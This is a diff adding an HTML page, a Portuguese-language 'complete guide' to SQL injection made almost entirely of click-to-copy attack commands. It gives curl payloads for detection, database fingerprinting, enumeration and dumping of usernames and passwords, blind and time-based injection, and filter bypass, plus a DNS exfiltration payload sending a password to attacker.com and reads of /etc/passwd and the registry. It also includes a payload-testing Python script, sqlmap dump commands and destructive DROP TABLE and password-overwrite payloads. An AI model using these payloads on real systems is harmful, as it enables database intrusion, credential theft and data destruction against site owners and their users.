@@ -1,0 +1,1066 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>SQL Injection - Guia Completo de Linha de Comando</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <style>
+        :root {
+            --primary: #1a365d;
+            --secondary: #2b6cb0;
+            --accent: #2d3748;
+            --light: #f7fafc;
+            --dark: #2d3748;
+            --text: #2d3748;
+            --text-light: #f7fafc;
+            --background: #ffffff;
+            --code-bg: #1a202c;
+            --warning: #e53e3e;
+            --card-bg: #ffffff;
+            --header-bg: linear-gradient(135deg, #1a365d, #2b6cb0);
+            --border-color: #e2e8f0;
+            --success: #38a169;
+            --terminal-bg: #000000;
+            --terminal-text: #00ff00;
+            --sidebar-bg: #f8fafc;
+            --sidebar-active: #e2e8f0;
+        }
+
+        [data-theme="dark"] {
+            --primary: #63b3ed;
+            --secondary: #90cdf4;
+            --accent: #81e6d9;
+            --light: #1a202c;
+            --dark: #f7fafc;
+            --text: #f7fafc;
+            --text-light: #f7fafc;
+            --background: #0f1419;
+            --code-bg: #0a0e14;
+            --warning: #fc8181;
+            --card-bg: #1a202c;
+            --header-bg: linear-gradient(135deg, #0f1419, #1a202c);
+            --border-color: #2d3748;
+            --success: #68d391;
+            --terminal-bg: #1a1a1a;
+            --terminal-text: #33ff33;
+            --sidebar-bg: #1a202c;
+            --sidebar-active: #2d3748;
+        }
+        
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+        }
+        
+        body {
+            background-color: var(--background);
+            color: var(--text);
+            line-height: 1.6;
+            min-height: 100vh;
+            font-size: 16px;
+            display: flex;
+            flex-direction: column;
+        }
+        
+        .container {
+            max-width: 1400px;
+            margin: 0 auto;
+            padding: 15px;
+            display: flex;
+            flex: 1;
+            gap: 20px;
+        }
+        
+        header {
+            background: var(--header-bg);
+            padding: 15px 0;
+            border-bottom: 3px solid var(--accent);
+        }
+        
+        .header-content {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            max-width: 1400px;
+            margin: 0 auto;
+            padding: 0 15px;
+        }
+        
+        h1, h2, h3, h4 {
+            color: var(--text-light);
+            margin-bottom: 15px;
+            font-weight: 600;
+        }
+        
+        h1 {
+            font-size: 1.8rem;
+            text-shadow: 0 1px 2px rgba(0, 0, 0, 0.3);
+        }
+        
+        .subtitle {
+            color: var(--text-light);
+            font-size: 1rem;
+            margin-top: 5px;
+            font-weight: 300;
+            opacity: 0.9;
+        }
+        
+        h2 {
+            font-size: 1.6rem;
+            margin-top: 25px;
+            color: var(--text);
+        }
+        
+        h3 {
+            font-size: 1.3rem;
+            margin-top: 20px;
+            color: var(--secondary);
+        }
+        
+        h4 {
+            font-size: 1.1rem;
+            color: var(--primary);
+            margin-top: 15px;
+        }
+        
+        p, li {
+            margin-bottom: 10px;
+            font-weight: 500;
+            font-size: 1rem;
+            color: var(--text);
+        }
+        
+        .warning {
+            background-color: var(--card-bg);
+            border: 2px solid var(--warning);
+            padding: 15px;
+            margin: 20px 0;
+            border-radius: 8px;
+        }
+        
+        .info-box {
+            background-color: var(--card-bg);
+            border: 1px solid var(--secondary);
+            padding: 15px;
+            margin: 15px 0;
+            border-radius: 8px;
+        }
+        
+        .terminal {
+            background-color: var(--terminal-bg);
+            color: var(--terminal-text);
+            border: 1px solid var(--border-color);
+            border-radius: 8px;
+            padding: 15px;
+            margin: 10px 0;
+            font-family: 'Consolas', 'Monaco', 'Courier New', monospace;
+            font-size: 0.9rem;
+            line-height: 1.4;
+            overflow-x: auto;
+            position: relative;
+        }
+        
+        .command {
+            color: var(--terminal-text);
+            margin-bottom: 5px;
+            white-space: nowrap;
+            display: flex;
+            align-items: flex-start;
+            gap: 8px;
+        }
+        
+        .comment {
+            color: #888;
+            font-style: italic;
+            font-size: 0.8rem;
+            margin-top: 3px;
+            margin-left: 25px;
+        }
+        
+        .prompt {
+            color: #00ffff;
+            flex-shrink: 0;
+        }
+        
+        .section {
+            background-color: var(--card-bg);
+            padding: 20px;
+            border-radius: 8px;
+            margin-bottom: 20px;
+            border: 1px solid var(--border-color);
+            flex: 1;
+        }
+        
+        ul, ol {
+            margin: 0 0 15px 20px;
+        }
+        
+        li {
+            margin-bottom: 8px;
+        }
+        
+        footer {
+            text-align: center;
+            margin-top: 20px;
+            padding: 20px;
+            background: var(--header-bg);
+            border-top: 3px solid var(--accent);
+            color: var(--text-light);
+        }
+        
+        .disclaimer {
+            background-color: var(--card-bg);
+            padding: 15px;
+            border: 2px solid var(--warning);
+            margin: 15px 0;
+            border-radius: 8px;
+        }
+        
+        .theme-toggle {
+            position: relative;
+            width: 50px;
+            height: 25px;
+            background: var(--dark);
+            border-radius: 12px;
+            cursor: pointer;
+            border: 2px solid var(--accent);
+        }
+        
+        .toggle-slider {
+            width: 17px;
+            height: 17px;
+            background: var(--accent);
+            border-radius: 50%;
+            transition: transform 0.3s;
+            transform: translateX(2px);
+            margin-top: 2px;
+        }
+        
+        [data-theme="dark"] .toggle-slider {
+            transform: translateX(27px);
+        }
+        
+        .theme-container {
+            display: flex;
+            align-items: center;
+            color: var(--text-light);
+            font-size: 0.9rem;
+            gap: 8px;
+        }
+        
+        .copy-notification {
+            position: fixed;
+            top: 10px;
+            right: 10px;
+            background: var(--success);
+            color: var(--text-light);
+            padding: 8px 12px;
+            border-radius: 3px;
+            z-index: 1000;
+            display: none;
+            font-size: 0.8rem;
+        }
+        
+        .tool-tag {
+            display: inline-block;
+            background: var(--primary);
+            color: white;
+            padding: 2px 8px;
+            border-radius: 3px;
+            font-size: 0.8rem;
+            margin-left: 5px;
+        }
+        
+        .danger-command {
+            color: #ff4444 !important;
+        }
+
+        .terminal::-webkit-scrollbar {
+            height: 6px;
+        }
+        
+        .terminal::-webkit-scrollbar-track {
+            background: var(--terminal-bg);
+        }
+        
+        .terminal::-webkit-scrollbar-thumb {
+            background: var(--terminal-text);
+            opacity: 0.5;
+            border-radius: 3px;
+        }
+
+        /* Sidebar */
+        .sidebar {
+            width: 250px;
+            background-color: var(--sidebar-bg);
+            border-radius: 8px;
+            padding: 15px;
+            height: fit-content;
+            position: sticky;
+            top: 20px;
+        }
+
+        .sidebar h3 {
+            margin-top: 0;
+            padding-bottom: 10px;
+            border-bottom: 1px solid var(--border-color);
+        }
+
+        .sidebar ul {
+            list-style: none;
+            margin: 0;
+        }
+
+        .sidebar li {
+            margin-bottom: 8px;
+        }
+
+        .sidebar a {
+            display: block;
+            padding: 8px 12px;
+            color: var(--text);
+            text-decoration: none;
+            border-radius: 4px;
+            transition: background-color 0.2s;
+        }
+
+        .sidebar a:hover {
+            background-color: var(--sidebar-active);
+        }
+
+        .sidebar a.active {
+            background-color: var(--primary);
+            color: white;
+        }
+
+        /* Header Actions */
+        .header-actions {
+            display: flex;
+            align-items: center;
+            gap: 15px;
+        }
+
+        .action-btn {
+            background: rgba(255, 255, 255, 0.2);
+            color: var(--text-light);
+            border: none;
+            padding: 8px 12px;
+            border-radius: 4px;
+            cursor: pointer;
+            display: flex;
+            align-items: center;
+            gap: 5px;
+            transition: background 0.3s;
+        }
+
+        .action-btn:hover {
+            background: rgba(255, 255, 255, 0.3);
+        }
+
+        /* Print Styles */
+        @media print {
+            .sidebar, .header-actions, .theme-container, footer {
+                display: none;
+            }
+            
+            .container {
+                max-width: 100%;
+                padding: 0;
+                display: block;
+            }
+            
+            .section {
+                box-shadow: none;
+                border: 1px solid #ccc;
+                page-break-inside: avoid;
+            }
+            
+            .terminal {
+                background-color: #f5f5f5;
+                color: #333;
+                border: 1px solid #ccc;
+                page-break-inside: avoid;
+            }
+            
+            h1, h2, h3, h4 {
+                color: #000;
+            }
+            
+            body {
+                background-color: white;
+                color: black;
+            }
+        }
+
+        /* Mobile Menu */
+        .mobile-menu-btn {
+            display: none;
+            background: none;
+            border: none;
+            color: var(--text-light);
+            font-size: 1.5rem;
+            cursor: pointer;
+        }
+
+        .mobile-menu {
+            display: none;
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background-color: var(--background);
+            z-index: 100;
+            padding: 20px;
+            overflow-y: auto;
+        }
+
+        .mobile-menu-header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-bottom: 20px;
+            padding-bottom: 10px;
+            border-bottom: 1px solid var(--border-color);
+        }
+
+        .close-menu {
+            background: none;
+            border: none;
+            color: var(--text);
+            font-size: 1.5rem;
+            cursor: pointer;
+        }
+
+        /* Responsive */
+        @media (max-width: 1024px) {
+            .container {
+                flex-direction: column;
+            }
+            
+            .sidebar {
+                width: 100%;
+                position: static;
+            }
+        }
+        
+        @media (max-width: 768px) {
+            .container {
+                padding: 10px;
+            }
+            
+            .header-content {
+                flex-direction: column;
+                gap: 15px;
+            }
+            
+            .terminal {
+                font-size: 0.8rem;
+                padding: 12px;
+            }
+            
+            h1 {
+                font-size: 1.5rem;
+            }
+            
+            .command {
+                white-space: normal;
+                word-break: break-all;
+            }
+            
+            .header-actions {
+                flex-wrap: wrap;
+                justify-content: center;
+            }
+            
+            .mobile-menu-btn {
+                display: block;
+            }
+            
+            .sidebar {
+                display: none;
+            }
+        }
+
+        @media (max-width: 480px) {
+            .terminal {
+                font-size: 0.75rem;
+                padding: 10px;
+            }
+            
+            .command {
+                flex-direction: column;
+                gap: 5px;
+            }
+            
+            .comment {
+                margin-left: 0;
+            }
+            
+            .header-actions {
+                gap: 8px;
+            }
+            
+            .action-btn {
+                padding: 6px 8px;
+                font-size: 0.8rem;
+            }
+        }
+    </style>
+</head>
+<body>
+    <header>
+        <div class="header-content">
+            <div>
+                <h1><i class="fas fa-database"></i> SQL Injection - Guia Completo</h1>
+                <p class="subtitle">Todos os Comandos de Linha de Comando</p>
+            </div>
+            <div class="header-actions">
+                <button class="action-btn" id="printBtn">
+                    <i class="fas fa-print"></i> Imprimir
+                </button>
+                <button class="action-btn" id="pdfBtn">
+                    <i class="fas fa-file-pdf"></i> Exportar PDF
+                </button>
+                <div class="theme-container">
+                    <span>Claro</span>
+                    <div class="theme-toggle" id="themeToggle">
+                        <div class="toggle-slider"></div>
+                    </div>
+                    <span>Escuro</span>
+                </div>
+                <button class="mobile-menu-btn" id="mobileMenuBtn">
+                    <i class="fas fa-bars"></i>
+                </button>
+            </div>
+        </div>
+    </header>
+    
+    <div class="container">
+        <div class="sidebar">
+            <h3><i class="fas fa-list"></i> Navegação</h3>
+            <ul>
+                <li><a href="#disclaimer" class="active"><i class="fas fa-exclamation-triangle"></i> Aviso</a></li>
+                <li><a href="#detection"><i class="fas fa-search"></i> Detecção</a></li>
+                <li><a href="#fingerprinting"><i class="fas fa-fingerprint"></i> Fingerprinting</a></li>
+                <li><a href="#enumeration"><i class="fas fa-sitemap"></i> Enumeração</a></li>
+                <li><a href="#extraction"><i class="fas fa-download"></i> Extração</a></li>
+                <li><a href="#blind"><i class="fas fa-eye-slash"></i> Blind SQLi</a></li>
+                <li><a href="#time-based"><i class="fas fa-clock"></i> Time-Based</a></li>
+                <li><a href="#bypass"><i class="fas fa-unlock"></i> Bypass</a></li>
+                <li><a href="#exfiltration"><i class="fas fa-external-link-alt"></i> Exfiltration</a></li>
+                <li><a href="#advanced"><i class="fas fa-cogs"></i> Comandos Avançados</a></li>
+                <li><a href="#python"><i class="fab fa-python"></i> Script Python</a></li>
+                <li><a href="#sqlmap"><i class="fas fa-toolbox"></i> sqlmap</a></li>
+                <li><a href="#dangerous"><i class="fas fa-skull-crossbones"></i> Comandos Perigosos</a></li>
+                <li><a href="#tips"><i class="fas fa-lightbulb"></i> Dicas</a></li>
+            </ul>
+        </div>
+
+        <div class="mobile-menu" id="mobileMenu">
+            <div class="mobile-menu-header">
+                <h3>Navegação</h3>
+                <button class="close-menu" id="closeMenu">
+                    <i class="fas fa-times"></i>
+                </button>
+            </div>
+            <ul>
+                <li><a href="#disclaimer" class="active"><i class="fas fa-exclamation-triangle"></i> Aviso</a></li>
+                <li><a href="#detection"><i class="fas fa-search"></i> Detecção</a></li>
+                <li><a href="#fingerprinting"><i class="fas fa-fingerprint"></i> Fingerprinting</a></li>
+                <li><a href="#enumeration"><i class="fas fa-sitemap"></i> Enumeração</a></li>
+                <li><a href="#extraction"><i class="fas fa-download"></i> Extração</a></li>
+                <li><a href="#blind"><i class="fas fa-eye-slash"></i> Blind SQLi</a></li>
+                <li><a href="#time-based"><i class="fas fa-clock"></i> Time-Based</a></li>
+                <li><a href="#bypass"><i class="fas fa-unlock"></i> Bypass</a></li>
+                <li><a href="#exfiltration"><i class="fas fa-external-link-alt"></i> Exfiltration</a></li>
+                <li><a href="#advanced"><i class="fas fa-cogs"></i> Comandos Avançados</a></li>
+                <li><a href="#python"><i class="fab fa-python"></i> Script Python</a></li>
+                <li><a href="#sqlmap"><i class="fas fa-toolbox"></i> sqlmap</a></li>
+                <li><a href="#dangerous"><i class="fas fa-skull-crossbones"></i> Comandos Perigosos</a></li>
+                <li><a href="#tips"><i class="fas fa-lightbulb"></i> Dicas</a></li>
+            </ul>
+        </div>
+
+        <div class="section">
+            <div class="disclaimer" id="disclaimer">
+                <p><i class="fas fa-exclamation-triangle"></i> <strong>AVISO:</strong> Apenas para testes autorizados.</p>
+            </div>
+
+            <h2><i class="fas fa-terminal"></i> Comandos de Linha de Comando - TODOS OS COMANDOS</h2>
+            
+            <div class="info-box">
+                <p>Lista completa com todos os comandos abordados anteriormente</p>
+            </div>
+
+            <h3 id="detection"><i class="fas fa-search"></i> Comandos Básicos de Detecção</h3>
+
+            <div class="terminal">
+                <div class="command">
+                    <span class="prompt">$</span> curl "http://exemplo.com/login?user=admin' OR 1=1 -- "
+                </div>
+                <div class="comment"># Teste básico de vulnerabilidade</div>
+            </div>
+
+            <div class="terminal">
+                <div class="command">
+                    <span class="prompt">$</span> curl "http://exemplo.com/login?user=admin' OR '1'='1"
+                </div>
+                <div class="comment"># Alternativa ao 1=1</div>
+            </div>
+
+            <div class="terminal">
+                <div class="command">
+                    <span class="prompt">$</span> curl "http://exemplo.com/produto?id=1' UNION SELECT 1 -- "
+                </div>
+                <div class="comment"># Teste UNION básico</div>
+            </div>
+
+            <div class="terminal">
+                <div class="command">
+                    <span class="prompt">$</span> curl "http://exemplo.com/produto?id=1' AND 1=1 -- "
+                </div>
+                <div class="comment"># Teste de comportamento normal</div>
+            </div>
+
+            <div class="terminal">
+                <div class="command">
+                    <span class="prompt">$</span> curl "http://exemplo.com/produto?id=1' AND 1=2 -- "
+                </div>
+                <div class="comment"># Teste de comportamento anormal</div>
+            </div>
+
+            <h3 id="fingerprinting"><i class="fas fa-fingerprint"></i> Fingerprinting de Banco de Dados</h3>
+
+            <div class="terminal">
+                <div class="command">
+                    <span class="prompt">$</span> curl "http://exemplo.com/produto?id=1' AND @@version LIKE '%MySQL%' -- "
+                </div>
+                <div class="comment"># Identificar MySQL</div>
+            </div>
+
+            <div class="terminal">
+                <div class="command">
+                    <span class="prompt">$</span> curl "http://exemplo.com/produto?id=1' UNION SELECT @@version,2,3 -- "
+                </div>
+                <div class="comment"># Extrair versão do MySQL</div>
+            </div>
+
+            <div class="terminal">
+                <div class="command">
+                    <span class="prompt">$</span> curl "http://exemplo.com/produto?id=1' AND version() LIKE '%PostgreSQL%' -- "
+                </div>
+                <div class="comment"># Identificar PostgreSQL</div>
+            </div>
+
+            <div class="terminal">
+                <div class="command">
+                    <span class="prompt">$</span> curl "http://exemplo.com/produto?id=1' UNION SELECT version(),2,3 -- "
+                </div>
+                <div class="comment"># Extrair versão do PostgreSQL</div>
+            </div>
+
+            <div class="terminal">
+                <div class="command">
+                    <span class="prompt">$</span> curl "http://exemplo.com/produto?id=1' AND @@version LIKE '%Microsoft%' -- "
+                </div>
+                <div class="comment"># Identificar SQL Server</div>
+            </div>
+
+            <h3 id="enumeration"><i class="fas fa-sitemap"></i> Enumeração de Estrutura</h3>
+
+            <div class="terminal">
+                <div class="command">
+                    <span class="prompt">$</span> curl "http://exemplo.com/produto?id=1' UNION SELECT table_name,2,3 FROM information_schema.tables -- "
+                </div>
+                <div class="comment"># Listar tabelas (MySQL)</div>
+            </div>
+
+            <div class="terminal">
+                <div class="command">
+                    <span class="prompt">$</span> curl "http://exemplo.com/produto?id=1' UNION SELECT column_name,2,3 FROM information_schema.columns WHERE table_name='users' -- "
+                </div>
+                <div class="comment"># Listar colunas da tabela users</div>
+            </div>
+
+            <div class="terminal">
+                <div class="command">
+                    <span class="prompt">$</span> curl "http://exemplo.com/produto?id=1' UNION SELECT CONCAT(table_name,':',column_name),2,3 FROM information_schema.columns -- "
+                </div>
+                <div class="comment"># Estrutura completa do banco</div>
+            </div>
+
+            <h3 id="extraction"><i class="fas fa-download"></i> Extração de Dados</h3>
+
+            <div class="terminal">
+                <div class="command">
+                    <span class="prompt">$</span> curl "http://exemplo.com/produto?id=1' UNION SELECT username,password,3 FROM users -- "
+                </div>
+                <div class="comment"># Extrair dados de usuários</div>
+            </div>
+
+            <div class="terminal">
+                <div class="command">
+                    <span class="prompt">$</span> curl "http://exemplo.com/produto?id=1' UNION SELECT CONCAT(username,':',password,':',email),2,3 FROM users -- "
+                </div>
+                <div class="comment"># Concatenar múltiplas colunas</div>
+            </div>
+
+            <div class="terminal">
+                <div class="command">
+                    <span class="prompt">$</span> curl "http://exemplo.com/produto?id=1' UNION SELECT username,password,3 FROM users LIMIT 1,1 -- "
+                </div>
+                <div class="comment"># Com limitações</div>
+            </div>
+
+            <h3 id="blind"><i class="fas fa-eye-slash"></i> Blind SQL Injection</h3>
+
+            <div class="terminal">
+                <div class="command">
+                    <span class="prompt">$</span> curl "http://exemplo.com/produto?id=1' AND SUBSTRING((SELECT password FROM users LIMIT 1),1,1)='a' -- "
+                </div>
+                <div class="comment"># Blind SQL - caractere por caractere</div>
+            </div>
+
+            <div class="terminal">
+                <div class="command">
+                    <span class="prompt">$</span> curl "http://exemplo.com/produto?id=1' AND ASCII(SUBSTRING((SELECT password FROM users LIMIT 1),1,1))=97 -- "
+                </div>
+                <div class="comment"># Blind SQL com valores ASCII</div>
+            </div>
+
+            <div class="terminal">
+                <div class="command">
+                    <span class="prompt">$</span> curl "http://exemplo.com/produto?id=1' AND (SELECT ASCII(SUBSTRING(password,1,1)) FROM users WHERE id=1) & 1 = 1 -- "
+                </div>
+                <div class="comment"># Detecção bit a bit</div>
+            </div>
+
+            <h3 id="time-based"><i class="fas fa-clock"></i> Time-Based SQL Injection</h3>
+
+            <div class="terminal">
+                <div class="command">
+                    <span class="prompt">$</span> time curl "http://exemplo.com/produto?id=1' AND IF(1=1,SLEEP(5),0) -- "
+                </div>
+                <div class="comment"># Time-based no MySQL</div>
+            </div>
+
+            <div class="terminal">
+                <div class="command">
+                    <span class="prompt">$</span> time curl "http://exemplo.com/produto?id=1'; WAITFOR DELAY '0:0:5' -- "
+                </div>
+                <div class="comment"># Time-based no SQL Server</div>
+            </div>
+
+            <div class="terminal">
+                <div class="command">
+                    <span class="prompt">$</span> time curl "http://exemplo.com/produto?id=1' AND (CASE WHEN (SELECT current_setting('is_superuser'))='on' THEN pg_sleep(5) ELSE pg_sleep(0) END) -- "
+                </div>
+                <div class="comment"># Time-based no PostgreSQL</div>
+            </div>
+
+            <h3 id="bypass"><i class="fas fa-unlock"></i> Técnicas de Bypass</h3>
+
+            <div class="terminal">
+                <div class="command">
+                    <span class="prompt">$</span> curl "http://exemplo.com/produto?id=1' OR CHAR(49)=CHAR(49) -- "
+                </div>
+                <div class="comment"># Encoding alternativo</div>
+            </div>
+
+            <div class="terminal">
+                <div class="command">
+                    <span class="prompt">$</span> curl "http://exemplo.com/produto?id=1' AND 1 IN(SELECT 1) -- "
+                </div>
+                <div class="comment"># Sintaxe alternativa</div>
+            </div>
+
+            <div class="terminal">
+                <div class="command">
+                    <span class="prompt">$</span> curl "http://exemplo.com/produto?id=1'/*!UNION*//*!50000SELECT*/1,2,3--"
+                </div>
+                <div class="comment"># Comentários aninhados</div>
+            </div>
+
+            <div class="terminal">
+                <div class="command">
+                    <span class="prompt">$</span> curl "http://exemplo.com/produto?id=1' OR 1 LIKE 1 -- "
+                </div>
+                <div class="comment"># Sintaxe não convencional</div>
+            </div>
+
+            <div class="terminal">
+                <div class="command">
+                    <span class="prompt">$</span> curl "http://exemplo.com/produto?id=1'/**/AND/**/1=0/**/UNION/**/ALL/**/SELECT/**/1,2,3,4,5,6-- -"
+                </div>
+                <div class="comment"># Com espaços no comentário</div>
+            </div>
+
+            <h3 id="exfiltration"><i class="fas fa-external-link-alt"></i> Out-of-Band Data Exfiltration</h3>
+
+            <div class="terminal">
+                <div class="command">
+                    <span class="prompt">$</span> curl "http://exemplo.com/produto?id=1' UNION SELECT LOAD_FILE(CONCAT('\\\\',(SELECT password FROM users LIMIT 1),'.attacker.com\\test')) -- "
+                </div>
+                <div class="comment"># DNS exfiltration - MySQL</div>
+            </div>
+
+            <h3 id="advanced"><i class="fas fa-cogs"></i> Comandos Avançados por Banco</h3>
+
+            <h4>MySQL Avançado</h4>
+            <div class="terminal">
+                <div class="command">
+                    <span class="prompt">$</span> curl "http://exemplo.com/produto?id=1' UNION SELECT CONVERT(LOAD_FILE('/etc/passwd') USING utf8) -- "
+                </div>
+                <div class="comment"># Leitura de arquivos com encoding</div>
+            </div>
+
+            <h4>PostgreSQL Avançado</h4>
+            <div class="terminal">
+                <div class="command">
+                    <span class="prompt">$</span> curl "http://exemplo.com/produto?id=1' UNION SELECT current_setting('data_directory'), current_setting('config_file'), current_setting('hba_file') -- "
+                </div>
+                <div class="comment"># Acesso a metadados sensíveis</div>
+            </div>
+
+            <h4>SQL Server Avançado</h4>
+            <div class="terminal">
+                <div class="command">
+                    <span class="prompt">$</span> curl "http://exemplo.com/produto?id=1' UNION SELECT master.dbo.fn_regread('HKEY_LOCAL_MACHINE', 'SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion', 'ProductName') -- "
+                </div>
+                <div class="comment"># Acesso ao registry</div>
+            </div>
+
+            <h3 id="python"><i class="fab fa-python"></i> Script Python Completo</h3>
+
+            <div class="terminal">
+                <div class="command">
+                    <span class="prompt">$</span> cat > sql_injection_tester.py << 'EOF'
+                </div>
+                <div class="command">import requests</div>
+                <div class="command">import time</div>
+                <div class="command"> </div>
+                <div class="command">target_url = "http://exemplo.com/produto.php?id=1"</div>
+                <div class="command"> </div>
+                <div class="command">payloads = [</div>
+                <div class="command">    "' OR 1=1 --",</div>
+                <div class="command">    "' UNION SELECT 1,2,3 --",</div>
+                <div class="command">    "' AND 1=2 --",</div>
+                <div class="command">    "' UNION SELECT @@version,2,3 --",</div>
+                <div class="command">    "' UNION SELECT table_name,2,3 FROM information_schema.tables --"</div>
+                <div class="command">]</div>
+                <div class="command"> </div>
+                <div class="command">for payload in payloads:</div>
+                <div class="command">    test_url = f"{target_url}{payload}"</div>
+                <div class="command">    try:</div>
+                <div class="command">        start_time = time.time()</div>
+                <div class="command">        response = requests.get(test_url, timeout=10)</div>
+                <div class="command">        end_time = time.time()</div>
+                <div class="command">        </div>
+                <div class="command">        print(f"Payload: {payload}")</div>
+                <div class="command">        print(f"Status: {response.status_code}")</div>
+                <div class="command">        print(f"Tempo: {end_time - start_time:.2f}s")</div>
+                <div class="command">        print("---")</div>
+                <div class="command">        </div>
+                <div class="command">    except Exception as e:</div>
+                <div class="command">        print(f"Erro com {payload}: {e}")</div>
+                <div class="command">EOF</div>
+                <div class="command">
+                    <span class="prompt">$</span> python3 sql_injection_tester.py
+                </div>
+                <div class="comment"># Script Python para testes automatizados</div>
+            </div>
+
+            <h3 id="sqlmap"><i class="fas fa-toolbox"></i> sqlmap - Comandos Completos</h3>
+
+            <div class="terminal">
+                <div class="command">
+                    <span class="prompt">$</span> sqlmap -u "http://exemplo.com/produto.php?id=1" --batch
+                </div>
+                <div class="comment"># Detecção automática básica</div>
+            </div>
+
+            <div class="terminal">
+                <div class="command">
+                    <span class="prompt">$</span> sqlmap -u "http://exemplo.com/produto.php?id=1" --tables --batch
+                </div>
+                <div class="comment"># Listar todas as tabelas</div>
+            </div>
+
+            <div class="terminal">
+                <div class="command">
+                    <span class="prompt">$</span> sqlmap -u "http://exemplo.com/produto.php?id=1" -D database -T users --columns --batch
+                </div>
+                <div class="comment"># Listar colunas da tabela users</div>
+            </div>
+
+            <div class="terminal">
+                <div class="command">
+                    <span class="prompt">$</span> sqlmap -u "http://exemplo.com/produto.php?id=1" -D database -T users --dump --batch
+                </div>
+                <div class="comment"># Extrair todos os dados da tabela users</div>
+            </div>
+
+            <div class="terminal">
+                <div class="command">
+                    <span class="prompt">$</span> sqlmap -u "http://exemplo.com/login.php" --data="username=admin&password=test" --batch
+                </div>
+                <div class="comment"># Testar formulário POST</div>
+            </div>
+
+            <div class="terminal">
+                <div class="command">
+                    <span class="prompt">$</span> sqlmap -u "http://exemplo.com/produto.php?id=1" --dbms=mysql --level=5 --risk=3 --batch
+                </div>
+                <div class="comment"># Teste avançado especificando DBMS</div>
+            </div>
+
+            <div class="warning" id="dangerous">
+                <h3><i class="fas fa-skull-crossbones"></i> COMANDOS PERIGOSOS</h3>
+                <div class="terminal">
+                    <div class="command danger-command">
+                        <span class="prompt">$</span> curl "http://exemplo.com/produto?id=1'; DROP TABLE users -- "
+                    </div>
+                </div>
+                <div class="terminal">
+                    <div class="command danger-command">
+                        <span class="prompt">$</span> curl "http://exemplo.com/produto?id=1'; DELETE FROM users -- "
+                    </div>
+                </div>
+                <div class="terminal">
+                    <div class="command danger-command">
+                        <span class="prompt">$</span> curl "http://exemplo.com/produto?id=1'; UPDATE users SET password='hacked' -- "
+                    </div>
+                </div>
+                <p>NUNCA execute sem autorização em ambientes de produção!</p>
+            </div>
+
+            <div class="info-box" id="tips">
+                <h3><i class="fas fa-lightbulb"></i> Dicas Completas</h3>
+                <ul>
+                    <li>Use <strong>Ctrl+C</strong> para interromper comandos longos</li>
+                    <li>Salve logs com <strong>&gt; log.txt</strong> no final dos comandos</li>
+                    <li>Use <strong>--batch</strong> no sqlmap para modo não interativo</li>
+                    <li>Teste sempre em <strong>ambientes controlados</strong> primeiro</li>
+                    <li>Documente <strong>todos os testes</strong> realizados</li>
+                </ul>
+            </div>
+        </div>
+    </div>
+    
+    <footer>
+        <div class="container">
+            <p><strong>SQL Injection - Guia Completo</strong></p>
+            <p>Todos os comandos - Layout Compacto e Centralizado</p>
+        </div>
+    </footer>
+
+    <div class="copy-notification" id="copyNotification">Comando copiado!</div>
+
+    <script>
+        // Theme Toggle
+        const themeToggle = document.getElementById('themeToggle');
+        const currentTheme = localStorage.getItem('theme') || 'light';
+        
+        document.documentElement.setAttribute('data-theme', currentTheme);
+        
+        themeToggle.addEventListener('click', () => {
+            const currentTheme = document.documentElement.getAttribute('data-theme');
+            const newTheme = currentTheme === 'light' ? 'dark' : 'light';
+            
+            document.documentElement.setAttribute('data-theme', newTheme);
+            localStorage.setItem('theme', newTheme);
+        });
+        
+        // Copy to Clipboard
+        document.addEventListener('DOMContentLoaded', function() {
+            const commands = document.querySelectorAll('.command');
+            const copyNotification = document.getElementById('copyNotification');
+            
+            commands.forEach(command => {
+                command.addEventListener('click', function() {
+                    const textToCopy = this.innerText.replace('$ ', '').trim();
+                    navigator.clipboard.writeText(textToCopy).then(() => {
+                        copyNotification.style.display = 'block';
+                        setTimeout(() => {
+                            copyNotification.style.display = 'none';
+                        }, 1500);
+                    });
+                });
+                
+                command.style.cursor = 'pointer';
+                command.title = "Clique para copiar";
+            });
+        });
+
+        // Print functionality
+        document.getElementById('printBtn').addEventListener('click', function() {
+            window.print();
+        });
+
+        // PDF Export functionality
+        document.getElementById('pdfBtn').addEventListener('click', function() {
+            alert('Para exportar como PDF, use a função de impressão do navegador e selecione "Salvar como PDF" como destino.');
+        });
+
+        // Mobile menu functionality
+        const mobileMenuBtn = document.getElementById('mobileMenuBtn');
+        const mobileMenu = document.getElementById('mobileMenu');
+        const closeMenu = document.getElementById('closeMenu');
+        
+        mobileMenuBtn.addEventListener('click', function() {
+            mobileMenu.style.display = 'block';
+        });
+        
+        closeMenu.addEventListener('click', function() {
+            mobileMenu.style.display = 'none';
+        });
+
+        // Smooth scrolling for anchor links
+        document.querySelectorAll('a[href^="#"]').forEach(anchor => {
+            anchor.addEventListener('click', function (e) {
+                e.preventDefault();
+                
+                const targetId = this.getAttribute('href');
+                if (targetId === '#') return;
+                
+                const targetElement = document.querySelector(targetId);
+                if (targetElement) {
+                    window.scrollTo({
+                        top: targetElement.offsetTop - 20,
+                        behavior: 'smooth'
+                    });
+                    
+                    // Close mobile menu if open
+                    mobileMenu.style.display = 'none';
+                }
+            });
+        });
+
+        // Update active nav link on scroll
+        window.addEventListener('scroll', function() {
+            const sections = document.querySelectorAll('.section h3, .warning, .info-box');
+            const navLinks = document.querySelectorAll('.sidebar a, .mobile-menu a');
+            
+            let currentSection = '';
+            
+            sections.forEach(section => {
+                const sectionTop = section.offsetTop;
+                if (pageYOffset >= sectionTop - 100) {
+                    currentSection = '#' + section.parentElement.id || section.id;
+                }
+            });
+            
+            navLinks.forEach(link => {
+                link.classList.remove('active');
+                if (link.getAttribute('href') === currentSection) {
+                    link.classList.add('active');
+                }
+            });
+        });
+    </script>
+</body>
+</html>
